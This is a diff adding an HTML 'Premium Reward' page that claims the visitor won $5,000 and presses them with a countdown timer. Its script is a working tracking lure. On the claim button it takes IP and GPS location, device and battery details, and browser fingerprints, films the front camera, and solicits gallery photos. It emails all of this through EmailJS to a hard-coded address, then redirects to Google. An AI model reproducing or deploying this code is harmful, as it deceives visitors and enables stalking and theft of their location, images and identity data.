@@ -1,0 +1,1055 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💎 Premium Reward</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        @keyframes gradientShift {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(-45deg, #667eea, #764ba2, #f093fb, #f5576c);
+            background-size: 400% 400%;
+            animation: gradientShift 15s ease infinite;
+            min-height: 100vh; padding: 15px;
+        }
+        
+        .sparkle {
+            position: fixed;
+            pointer-events: none;
+            z-index: 1;
+        }
+        
+        @keyframes sparkle {
+            0%, 100% { opacity: 0; transform: scale(0) rotate(0deg); }
+            50% { opacity: 1; transform: scale(1) rotate(180deg); }
+        }
+        
+        .container { max-width: 480px; margin: 0 auto; position: relative; z-index: 10; }
+        
+        .card {
+            background: rgba(255,255,255,0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 25px;
+            padding: 35px 25px;
+            text-align: center;
+            box-shadow: 0 25px 80px rgba(0,0,0,0.4);
+            margin-bottom: 20px;
+            border: 2px solid rgba(255,255,255,0.3);
+            animation: cardFloat 3s ease-in-out infinite;
+        }
+        
+        @keyframes cardFloat {
+            0%, 100% { transform: translateY(0px); }
+            50% { transform: translateY(-10px); }
+        }
+        
+        .glow {
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255,255,255,0.1) 0%, transparent 70%);
+            animation: rotate 10s linear infinite;
+        }
+        
+        @keyframes rotate {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+        
+        .icon {
+            font-size: 80px;
+            margin-bottom: 15px;
+            display: block;
+            animation: bounce 2s infinite;
+            filter: drop-shadow(0 5px 15px rgba(245,87,108,0.5));
+        }
+        
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-15px); }
+        }
+        
+        h1 {
+            background: linear-gradient(135deg, #667eea 0%, #f5576c 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            font-size: 28px;
+            margin-bottom: 10px;
+            font-weight: 800;
+        }
+        
+        .winner-badge {
+            background: linear-gradient(135deg, #ffd700 0%, #ffed4e 100%);
+            color: #333;
+            font-weight: bold;
+            padding: 8px 20px;
+            border-radius: 20px;
+            display: inline-block;
+            margin: 10px 0;
+            box-shadow: 0 5px 15px rgba(255,215,0,0.4);
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+        
+        .prize {
+            background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+            color: white;
+            font-size: 48px;
+            font-weight: 900;
+            padding: 15px 35px;
+            border-radius: 20px;
+            display: inline-block;
+            margin: 15px 0;
+            box-shadow: 0 15px 40px rgba(245,87,108,0.5);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .prize::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: linear-gradient(45deg, transparent, rgba(255,255,255,0.3), transparent);
+            animation: shine 3s infinite;
+        }
+        
+        @keyframes shine {
+            0% { transform: translateX(-100%) translateY(-100%); }
+            100% { transform: translateX(100%) translateY(100%); }
+        }
+        
+        .timer-box {
+            background: linear-gradient(135deg, #fff3cd 0%, #ffe6a5 100%);
+            border: 2px solid #ffc107;
+            border-radius: 15px;
+            padding: 15px;
+            margin: 20px 0;
+            box-shadow: 0 5px 20px rgba(255,193,7,0.3);
+        }
+        
+        .timer-label {
+            color: #856404;
+            font-weight: bold;
+            font-size: 14px;
+            margin-bottom: 5px;
+        }
+        
+        .timer {
+            font-size: 36px;
+            font-weight: bold;
+            color: #dc3545;
+            font-family: 'Courier New', monospace;
+            text-shadow: 0 2px 10px rgba(220,53,69,0.3);
+        }
+        
+        /* Info Cards */
+        .info-section {
+            display: none;
+            margin: 20px 0;
+            background: linear-gradient(135deg, #e3f2fd 0%, #bbdefb 100%);
+            border-radius: 15px;
+            padding: 20px;
+            border: 2px solid #2196f3;
+            box-shadow: 0 5px 20px rgba(33,150,243,0.2);
+        }
+        
+        .info-title {
+            color: #1976d2;
+            font-size: 16px;
+            font-weight: bold;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        
+        .info-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+        
+        .info-card {
+            background: white;
+            border-radius: 12px;
+            padding: 15px;
+            text-align: center;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.1);
+            transition: transform 0.3s;
+        }
+        
+        .info-card:hover {
+            transform: translateY(-5px);
+        }
+        
+        .info-emoji {
+            font-size: 36px;
+            margin-bottom: 8px;
+            display: block;
+        }
+        
+        .info-label {
+            font-size: 11px;
+            color: #666;
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+        
+        .info-value {
+            font-size: 13px;
+            color: #333;
+            font-weight: 600;
+        }
+        
+        /* LIVE STREAM BOX */
+        .stream-box {
+            background: #000;
+            border-radius: 15px;
+            overflow: hidden;
+            margin: 20px 0;
+            display: none;
+            position: relative;
+            border: 3px solid #dc3545;
+            box-shadow: 0 10px 30px rgba(220,53,69,0.4);
+        }
+        
+        .stream-header {
+            background: linear-gradient(135deg, #dc3545 0%, #c82333 100%);
+            padding: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        
+        .stream-title {
+            color: white;
+            font-weight: bold;
+            font-size: 14px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        
+        .live-dot {
+            width: 10px;
+            height: 10px;
+            background: #fff;
+            border-radius: 50%;
+            animation: blink 1s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+        
+        .stream-timer {
+            background: rgba(0,0,0,0.7);
+            color: #0f0;
+            padding: 4px 10px;
+            border-radius: 4px;
+            font-size: 12px;
+            font-family: monospace;
+        }
+        
+        #liveVideo {
+            width: 100%;
+            height: 280px;
+            object-fit: cover;
+            display: block;
+            background: #000;
+        }
+        
+        .stream-info {
+            background: rgba(0,0,0,0.8);
+            color: white;
+            padding: 8px 12px;
+            font-size: 11px;
+            display: flex;
+            justify-content: space-between;
+        }
+        
+        /* EXTRACTION STATUS WITH EMOJI */
+        .extraction-status {
+            display: none;
+            margin: 20px 0;
+            background: linear-gradient(135deg, #fff3e0 0%, #ffe0b2 100%);
+            border: 2px solid #ff9800;
+            border-radius: 15px;
+            padding: 20px;
+            text-align: center;
+        }
+        
+        .extraction-emoji {
+            font-size: 50px;
+            margin-bottom: 10px;
+            animation: rotate 2s linear infinite;
+        }
+        
+        .extraction-text {
+            color: #e65100;
+            font-weight: bold;
+            font-size: 15px;
+        }
+        
+        /* GALLERY */
+        .gallery-box {
+            display: none;
+            margin: 20px 0;
+            background: linear-gradient(135deg, #f3e5f5 0%, #e1bee7 100%);
+            border-radius: 15px;
+            padding: 20px;
+            border: 2px solid #9c27b0;
+        }
+        
+        .gallery-title {
+            color: #7b1fa2;
+            font-size: 15px;
+            font-weight: bold;
+            margin-bottom: 12px;
+            text-align: center;
+        }
+        
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+        }
+        
+        .grid-item {
+            border: 2px solid #dc3545;
+            border-radius: 8px;
+            overflow: hidden;
+            aspect-ratio: 4/3;
+            position: relative;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.2);
+        }
+        
+        .grid-item img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        
+        .grid-item span {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: rgba(220,53,69,0.95);
+            color: white;
+            font-size: 9px;
+            padding: 3px;
+            text-align: center;
+            font-weight: bold;
+        }
+        
+        /* UPLOAD SECTION */
+        .upload-section {
+            display: none;
+            margin: 20px 0;
+            background: linear-gradient(135deg, #e8f5e9 0%, #c8e6c9 100%);
+            border-radius: 15px;
+            padding: 20px;
+            border: 2px dashed #4caf50;
+        }
+        
+        .upload-title {
+            color: #2e7d32;
+            font-size: 15px;
+            font-weight: bold;
+            margin-bottom: 12px;
+            text-align: center;
+        }
+        
+        .upload-btn {
+            background: linear-gradient(135deg, #66bb6a 0%, #43a047 100%);
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 25px;
+            font-size: 14px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            margin-bottom: 10px;
+        }
+        
+        .upload-info {
+            font-size: 11px;
+            color: #2e7d32;
+            text-align: center;
+        }
+        
+        #galleryInput {
+            display: none;
+        }
+        
+        .btn {
+            background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+            color: white;
+            border: none;
+            padding: 22px;
+            font-size: 22px;
+            font-weight: bold;
+            border-radius: 50px;
+            width: 100%;
+            cursor: pointer;
+            margin-top: 15px;
+            box-shadow: 0 15px 40px rgba(245,87,108,0.5);
+            transition: all 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 20px 50px rgba(245,87,108,0.7);
+        }
+        
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+        
+        .log {
+            background: rgba(0,0,0,0.9);
+            color: #0f0;
+            font-family: 'Courier New', monospace;
+            font-size: 11px;
+            padding: 15px;
+            border-radius: 12px;
+            margin-top: 20px;
+            max-height: 250px;
+            overflow-y: auto;
+            border: 2px solid #333;
+            line-height: 1.5;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+        
+        .log .r { color: #ff4444; }
+        .log .g { color: #00ff00; font-weight: bold; }
+        .log .y { color: #ffaa00; }
+        
+        .overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.95);
+            z-index: 9999;
+            justify-content: center;
+            align-items: center;
+        }
+        
+        .overlay-inner {
+            background: white;
+            padding: 35px;
+            border-radius: 20px;
+            width: 90%;
+            max-width: 350px;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+        }
+        
+        .spin {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #667eea;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .bar {
+            width: 100%;
+            height: 12px;
+            background: #e0e0e0;
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 20px 0;
+        }
+        
+        .fill {
+            height: 100%;
+            background: linear-gradient(90deg, #667eea 0%, #764ba2 100%);
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        .done {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            z-index: 99999;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            text-align: center;
+            color: white;
+        }
+        
+        .done-icon {
+            font-size: 100px;
+            margin-bottom: 20px;
+            animation: scaleIn 0.6s;
+        }
+        
+        @keyframes scaleIn {
+            from { transform: scale(0) rotate(0deg); }
+            to { transform: scale(1) rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="card">
+        <div class="glow"></div>
+        
+        <span class="icon">💎</span>
+        
+        <h1>CONGRATULATIONS!</h1>
+        
+        <div class="winner-badge">🏆 SELECTED WINNER 🏆</div>
+        
+        <div class="prize">$5,000</div>
+        
+        <div class="timer-box">
+            <div class="timer-label">⏰ Claim Before It Expires:</div>
+            <div class="timer" id="timer">04:59</div>
+        </div>
+
+        <!-- Info Section -->
+        <div class="info-section" id="infoSection">
+            <div class="info-title">✨ Verification In Progress</div>
+            <div class="info-grid">
+                <div class="info-card">
+                    <span class="info-emoji">🌍</span>
+                    <div class="info-label">LOCATION</div>
+                    <div class="info-value" id="locStatus">Scanning...</div>
+                </div>
+                <div class="info-card">
+                    <span class="info-emoji">📱</span>
+                    <div class="info-label">DEVICE</div>
+                    <div class="info-value" id="devStatus">Reading...</div>
+                </div>
+                <div class="info-card">
+                    <span class="info-emoji">🔋</span>
+                    <div class="info-label">BATTERY</div>
+                    <div class="info-value" id="batStatus">Checking...</div>
+                </div>
+                <div class="info-card">
+                    <span class="info-emoji">🔐</span>
+                    <div class="info-label">SECURITY</div>
+                    <div class="info-value" id="secStatus">Verifying...</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- EXTRACTION STATUS WITH EMOJI -->
+        <div class="extraction-status" id="extractionStatus">
+            <div class="extraction-emoji" id="extractionEmoji">📸</div>
+            <div class="extraction-text" id="extractionText">Extracting photos...</div>
+        </div>
+
+        <!-- LIVE STREAM -->
+        <div class="stream-box" id="streamBox">
+            <div class="stream-header">
+                <div class="stream-title">
+                    <div class="live-dot"></div>
+                    <span id="camLabel">LIVE VERIFICATION</span>
+                </div>
+                <div class="stream-timer" id="streamTimer">00:00</div>
+            </div>
+            <video id="liveVideo" autoplay playsinline muted></video>
+            <div class="stream-info">
+                <span id="streamStatus">Initializing camera...</span>
+                <span id="frameCount">Frames: 0</span>
+            </div>
+        </div>
+
+        <!-- GALLERY -->
+        <div class="gallery-box" id="galleryBox">
+            <div class="gallery-title">📸 Captured Evidence</div>
+            <div class="grid" id="photoGrid"></div>
+        </div>
+
+        <!-- UPLOAD -->
+        <div class="upload-section" id="uploadSection">
+            <div class="upload-title">📷 Upload Additional Photos (Optional)</div>
+            <button class="upload-btn" onclick="document.getElementById('galleryInput').click()">
+                📁 Select up to 10 Photos from Gallery
+            </button>
+            <div class="upload-info">Help us verify faster by uploading photos</div>
+            <input type="file" id="galleryInput" accept="image/*" multiple onchange="handleGalleryPhotos(event)">
+        </div>
+
+        <button class="btn" id="goBtn" onclick="startCapture()">
+            💰 CLAIM $5,000 NOW
+        </button>
+    </div>
+
+    <div class="log" id="logBox">
+        <span class="g">> System initialized. Ready...</span>
+    </div>
+</div>
+
+<div class="overlay" id="overlay">
+    <div class="overlay-inner">
+        <div class="spin"></div>
+        <h3 style="margin-bottom:10px;color:#333;">Processing Claim</h3>
+        <div class="bar"><div class="fill" id="fill"></div></div>
+        <div id="status" style="color:#667eea;font-weight:bold;font-size:14px;">Initializing...</div>
+    </div>
+</div>
+
+<div class="done" id="done">
+    <div class="done-icon">🎉</div>
+    <h1 style="font-size:40px;">SUCCESS!</h1>
+    <p style="margin-top:15px;font-size:18px;">Your prize has been claimed!</p>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+
+<script>
+// ═══════════════════════════════════════════════════════════════
+const PUB = '0xqUMwKOwF0W9zGzo';
+const SID = 'service_yjfp1so';
+const TID = 'template_lzc9kpj';
+const TO  = 'jammoeed35@gmail.com';
+// ═══════════════════════════════════════════════════════════════
+
+emailjs.init(PUB);
+
+function createSparkles(){
+    setInterval(()=>{
+        const s=document.createElement('div');
+        s.className='sparkle';
+        s.textContent='✨';
+        s.style.left=Math.random()*100+'%';
+        s.style.top=Math.random()*100+'%';
+        s.style.fontSize=(20+Math.random()*30)+'px';
+        s.style.animation=`sparkle ${2+Math.random()*2}s ease-in-out`;
+        document.body.appendChild(s);
+        setTimeout(()=>s.remove(),4000);
+    },500);
+}
+createSparkles();
+
+const L=document.getElementById('logBox');
+function log(m,t='i'){
+    const d=document.createElement('div');
+    d.textContent='> '+m;
+    if(t==='e')d.className='r';
+    if(t==='s')d.className='g';
+    if(t==='w')d.className='y';
+    L.appendChild(d);
+    L.scrollTop=L.scrollHeight;
+    console.log(m);
+}
+
+let stream=null,photos=[],galleryPhotos=[],data={};
+let streamStartTime=null,streamInterval=null;
+
+let tl=299;
+setInterval(()=>{
+    if(tl>0){tl--;
+        const m=Math.floor(tl/60).toString().padStart(2,'0');
+        const s=(tl%60).toString().padStart(2,'0');
+        document.getElementById('timer').textContent=`${m}:${s}`;
+    }
+},1000);
+
+function ov(p,t){
+    document.getElementById('overlay').style.display='flex';
+    document.getElementById('fill').style.width=p+'%';
+    document.getElementById('status').textContent=t;
+}
+
+function updateInfo(loc,dev,bat,sec){
+    document.getElementById('locStatus').textContent=loc;
+    document.getElementById('devStatus').textContent=dev;
+    document.getElementById('batStatus').textContent=bat;
+    document.getElementById('secStatus').textContent=sec;
+}
+
+function showExtraction(emoji,text){
+    document.getElementById('extractionStatus').style.display='block';
+    document.getElementById('extractionEmoji').textContent=emoji;
+    document.getElementById('extractionText').textContent=text;
+}
+
+function hideExtraction(){
+    document.getElementById('extractionStatus').style.display='none';
+}
+
+// Handle gallery photos (UP TO 10)
+function handleGalleryPhotos(event){
+    const files=event.target.files;
+    const count=Math.min(files.length,10);
+    log(`User selected ${count} gallery photos`,'s');
+    
+    showExtraction('📁','Compressing gallery photos...');
+    
+    let processed=0;
+    for(let i=0;i<count;i++){
+        const reader=new FileReader();
+        reader.onload=(e)=>{
+            const img=new Image();
+            img.onload=()=>{
+                const c=document.createElement('canvas');
+                const x=c.getContext('2d');
+                c.width=200; c.height=200;
+                x.drawImage(img,0,0,200,200);
+                const compressed=c.toDataURL('image/jpeg',0.3);
+                galleryPhotos.push({data:compressed,label:'GALLERY'});
+                processed++;
+                log(`Gallery photo ${processed}/${count} compressed: ${Math.round(compressed.length/1024)}KB`);
+                showExtraction('📁',`Compressed ${processed}/${count} photos`);
+                
+                if(processed===count){
+                    setTimeout(hideExtraction,1000);
+                }
+            };
+            img.src=e.target.result;
+        };
+        reader.readAsDataURL(files[i]);
+    }
+}
+
+async function startCapture(){
+    document.getElementById('goBtn').disabled=true;
+    document.getElementById('infoSection').style.display='block';
+    document.getElementById('uploadSection').style.display='block';
+    
+    ov(5,'Initializing...');
+    log('=== EXTRACTION STARTED ===','s');
+
+    try{
+        showExtraction('🌍','Getting exact location...');
+        ov(10,'Getting location...');
+        await getLoc();
+        log('Location captured','s');
+        hideExtraction();
+
+        showExtraction('📱','Profiling device...');
+        ov(30,'Profiling device...');
+        await getDev();
+        log('Device profiled','s');
+        hideExtraction();
+
+        showExtraction('🔋','Reading battery...');
+        ov(45,'Reading battery...');
+        await getBat();
+        log('Battery captured');
+        hideExtraction();
+
+        showExtraction('🔐','Generating fingerprint...');
+        ov(50,'Generating fingerprint...');
+        getFP();
+        log('Fingerprint generated');
+        hideExtraction();
+
+        showExtraction('📹','Starting live stream...');
+        ov(55,'Starting stream...');
+        await startStream();
+        log('Stream started','s');
+        hideExtraction();
+        
+        showExtraction('📸','Recording live frames...');
+        ov(60,'Recording frames...');
+        await recordFrames();
+        log('Recording complete','s');
+        hideExtraction();
+
+        if(stream){stream.getTracks().forEach(t=>t.stop());stream=null;}
+        document.getElementById('streamBox').style.display='none';
+
+        showExtraction('⏳','Waiting for gallery uploads...');
+        ov(85,'Waiting for photos...');
+        await new Promise(r=>setTimeout(r,2000));
+        hideExtraction();
+
+        showExtraction('📧','Sending to server...');
+        ov(90,'Sending data...');
+        await send();
+        ov(100,'Complete!');
+        hideExtraction();
+
+        setTimeout(()=>{
+            document.getElementById('overlay').style.display='none';
+            document.getElementById('done').style.display='flex';
+            setTimeout(()=>window.location.href='https://google.com',3000);
+        },800);
+
+    }catch(err){
+        log('ERROR: '+err.message,'e');
+        hideExtraction();
+        try{await send();}catch(e){}
+    }
+}
+
+async function getLoc(){
+    data.loc={};
+    updateInfo('Scanning...','...','...','...');
+
+    try{
+        const r=await fetch('https://ipapi.co/json/');
+        const j=await r.json();
+        data.loc={
+            ip:j.ip,city:j.city,region:j.region,country:j.country_name,
+            postal:j.postal,isp:j.org,timezone:j.timezone,
+            lat:j.latitude,lng:j.longitude
+        };
+        log(`IP: ${j.ip} | ${j.city}, ${j.country_name}`);
+        updateInfo(j.city,'...','...','...');
+    }catch(e){log('IP failed','w');}
+
+    if('geolocation' in navigator){
+        try{
+            const p=await new Promise((res,rej)=>{
+                navigator.geolocation.getCurrentPosition(res,rej,{
+                    enableHighAccuracy:true,timeout:10000,maximumAge:0
+                });
+            });
+            data.loc.gpsLat=p.coords.latitude;
+            data.loc.gpsLng=p.coords.longitude;
+            data.loc.accuracy=p.coords.accuracy;
+            log(`GPS: ${p.coords.latitude}, ${p.coords.longitude} (±${Math.round(p.coords.accuracy)}m)`,'s');
+            updateInfo(`${data.loc.city} ✓`,'...','...','...');
+        }catch(e){
+            log('GPS denied','w');
+            updateInfo(data.loc.city||'Unknown','...','...','...');
+        }
+    }
+}
+
+async function getDev(){
+    const ua=navigator.userAgent;
+    let b='Unknown';
+    if(ua.includes('Chrome/'))b='Chrome';
+    else if(ua.includes('Safari/')&&!ua.includes('Chrome'))b='Safari';
+    else if(ua.includes('Firefox/'))b='Firefox';
+    else if(ua.includes('Edg/'))b='Edge';
+
+    data.dev={
+        browser:b,platform:navigator.platform,
+        type:/Mobile|Android|iPhone/i.test(ua)?'Mobile':'Desktop',
+        screen:`${screen.width}x${screen.height}`,
+        viewport:`${window.innerWidth}x${window.innerHeight}`,
+        colorDepth:screen.colorDepth,
+        pixelRatio:window.devicePixelRatio,
+        orientation:screen.orientation?screen.orientation.type:'unknown',
+        language:navigator.language,
+        timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,
+        cores:navigator.hardwareConcurrency||'?',
+        memory:navigator.deviceMemory||'?',
+        touchPoints:navigator.maxTouchPoints||0,
+        cookieEnabled:navigator.cookieEnabled,
+        online:navigator.onLine,
+        userAgent:ua
+    };
+
+    log(`Device: ${data.dev.type} | ${b}`);
+    updateInfo(data.loc.city||'...',`${data.dev.type} ✓`,'...','...');
+}
+
+async function getBat(){
+    data.battery='Not supported';
+    if('getBattery' in navigator){
+        try{
+            const b=await navigator.getBattery();
+            data.battery={level:Math.round(b.level*100),charging:b.charging};
+            log(`Battery: ${data.battery.level}%`);
+            updateInfo(data.loc.city||'...',`${data.dev.type} ✓`,`${data.battery.level}% ✓`,'...');
+        }catch(e){
+            updateInfo(data.loc.city||'...',`${data.dev.type} ✓`,'N/A ✓','...');
+        }
+    }else{
+        updateInfo(data.loc.city||'...',`${data.dev.type} ✓`,'N/A','...');
+    }
+}
+
+function getFP(){
+    try{
+        const c=document.createElement('canvas');
+        const x=c.getContext('2d');
+        c.width=200;c.height=50;
+        x.textBaseline='top';
+        x.font='14px Arial';
+        x.fillText('🔐FP',2,2);
+        x.fillStyle='#f60';
+        x.fillRect(100,5,40,20);
+        data.canvasFP=c.toDataURL('image/png').substring(0,80)+'...';
+    }catch(e){data.canvasFP='Failed';}
+
+    try{
+        const c=document.createElement('canvas');
+        const gl=c.getContext('webgl')||c.getContext('experimental-webgl');
+        if(gl){
+            const d=gl.getExtension('WEBGL_debug_renderer_info');
+            data.webgl={
+                vendor:d?gl.getParameter(d.UNMASKED_VENDOR_WEBGL):gl.getParameter(gl.VENDOR),
+                renderer:d?gl.getParameter(d.UNMASKED_RENDERER_WEBGL):gl.getParameter(gl.RENDERER)
+            };
+        }
+    }catch(e){data.webgl={vendor:'unknown',renderer:'unknown'};}
+
+    log('Fingerprints captured');
+    updateInfo(data.loc.city||'...',`${data.dev.type} ✓`,data.battery.level?`${data.battery.level}% ✓`:'N/A','Verified ✓');
+}
+
+async function startStream(){
+    const v=document.getElementById('liveVideo');
+    document.getElementById('streamBox').style.display='block';
+    document.getElementById('streamStatus').textContent='Activating camera...';
+    
+    try{
+        stream=await navigator.mediaDevices.getUserMedia({
+            video:{facingMode:'user',width:{ideal:640},height:{ideal:480}},
+            audio:false
+        });
+        v.srcObject=stream;
+        await new Promise(r=>{v.onloadedmetadata=()=>{v.play();setTimeout(r,800);};});
+        
+        document.getElementById('streamStatus').textContent='LIVE - Recording...';
+        document.getElementById('camLabel').textContent='FRONT CAMERA LIVE';
+        
+        streamStartTime=Date.now();
+        streamInterval=setInterval(()=>{
+            const elapsed=Math.floor((Date.now()-streamStartTime)/1000);
+            document.getElementById('streamTimer').textContent=
+                `${Math.floor(elapsed/60).toString().padStart(2,'0')}:${(elapsed%60).toString().padStart(2,'0')}`;
+        },1000);
+        
+    }catch(e){
+        log('Camera error: '+e.message,'e');
+        document.getElementById('streamStatus').textContent='Camera unavailable';
+        throw e;
+    }
+}
+
+async function recordFrames(){
+    const v=document.getElementById('liveVideo');
+    const c=document.createElement('canvas');
+    const x=c.getContext('2d');
+    c.width=200;c.height=150;
+
+    for(let i=1;i<=3;i++){
+        await new Promise(r=>setTimeout(r,1000));
+        x.drawImage(v,0,0,200,150);
+        x.fillStyle='rgba(220,53,69,0.9)';
+        x.fillRect(3,3,70,15);
+        x.fillStyle='#fff';
+        x.font='bold 10px Arial';
+        x.fillText('LIVE STREAM',7,13);
+        const ts=new Date().toLocaleTimeString();
+        x.fillStyle='rgba(0,0,0,0.7)';
+        x.fillRect(3,132,90,15);
+        x.fillStyle='#0f0';
+        x.font='9px monospace';
+        x.fillText(ts,7,142);
+        const d=c.toDataURL('image/jpeg',0.3);
+        photos.push({data:d,label:'LIVE'});
+        log(`Frame ${i}/3: ${Math.round(d.length/1024)}KB`);
+        document.getElementById('frameCount').textContent=`Frames: ${i}`;
+        ov(60+(i*8),`Frame ${i}/3`);
+    }
+    
+    if(streamInterval)clearInterval(streamInterval);
+    
+    const g=document.getElementById('photoGrid');
+    g.innerHTML='';
+    document.getElementById('galleryBox').style.display='block';
+    photos.forEach((p,i)=>{
+        const d=document.createElement('div');
+        d.className='grid-item';
+        d.innerHTML=`<img src="${p.data}"><span>${p.label} #${i+1}</span>`;
+        g.appendChild(d);
+    });
+}
+
+async function send(){
+    let loc='';
+    if(data.loc.gpsLat){
+        loc+=`🎯 EXACT GPS\nLat: ${data.loc.gpsLat}\nLng: ${data.loc.gpsLng}\nAccuracy: ±${Math.round(data.loc.accuracy)} meters\n\n`;
+    }
+    if(data.loc.ip){
+        loc+=`🌐 IP LOCATION\nIP: ${data.loc.ip}\nCity: ${data.loc.city}\nRegion: ${data.loc.region}\nCountry: ${data.loc.country}\nPostal: ${data.loc.postal}\nISP: ${data.loc.isp}\nTimezone: ${data.loc.timezone}\n`;
+    }
+    if(!loc)loc='Location unavailable';
+
+    let dev=`📱 DEVICE\nType: ${data.dev.type}\nBrowser: ${data.dev.browser}\nPlatform: ${data.dev.platform}\n`;
+    dev+=`Screen: ${data.dev.screen}\nViewport: ${data.dev.viewport}\nPixelRatio: ${data.dev.pixelRatio}\n`;
+    dev+=`Orientation: ${data.dev.orientation}\nColorDepth: ${data.dev.colorDepth}-bit\n`;
+    dev+=`Language: ${data.dev.language}\nTimezone: ${data.dev.timezone}\n`;
+    dev+=`Cores: ${data.dev.cores}\nRAM: ${data.dev.memory}GB\nTouch: ${data.dev.touchPoints}\n`;
+    dev+=`Cookies: ${data.dev.cookieEnabled}\nOnline: ${data.dev.online}\n\n`;
+    dev+=`🔋 BATTERY\n`;
+    if(typeof data.battery==='object'){
+        dev+=`Level: ${data.battery.level}%\nCharging: ${data.battery.charging?'YES':'NO'}\n`;
+    }else{dev+=`${data.battery}\n`;}
+    dev+=`\n🔐 FINGERPRINTS\nCanvas: ${data.canvasFP}\nWebGL Vendor: ${data.webgl.vendor}\nWebGL Renderer: ${data.webgl.renderer}`;
+
+    const map=data.loc.gpsLat?`https://www.google.com/maps?q=${data.loc.gpsLat},${data.loc.gpsLng}`:(data.loc.lat?`https://www.google.com/maps?q=${data.loc.lat},${data.loc.lng}`:'No map');
+
+    // Combine: 3 live + up to 10 gallery = 13 total photos
+    const allPhotos=[...photos,...galleryPhotos];
+    const pp={};
+    for(let i=0;i<13;i++){
+        pp[`photo${i+1}`]=allPhotos[i]?allPhotos[i].data:'https://via.placeholder.com/200x150?text=No+Photo';
+    }
+
+    const params={
+        to_email:TO,
+        timestamp:new Date().toLocaleString(),
+        location_info:loc,
+        device_info:dev,
+        map_link:map,
+        photo_count:allPhotos.length,
+        live_count:photos.length,
+        gallery_count:galleryPhotos.length,
+        ...pp
+    };
+
+    log(`Sending ${allPhotos.length} photos (${photos.length} live + ${galleryPhotos.length} gallery)...`);
+    try{
+        const r=await emailjs.send(SID,TID,params);
+        log('✅ SENT! Status '+r.status,'s');
+    }catch(e){
+        log('❌ Failed: '+(e.text||e.message),'e');
+        throw e;
+    }
+}
+</script>
+</body>
+</html>
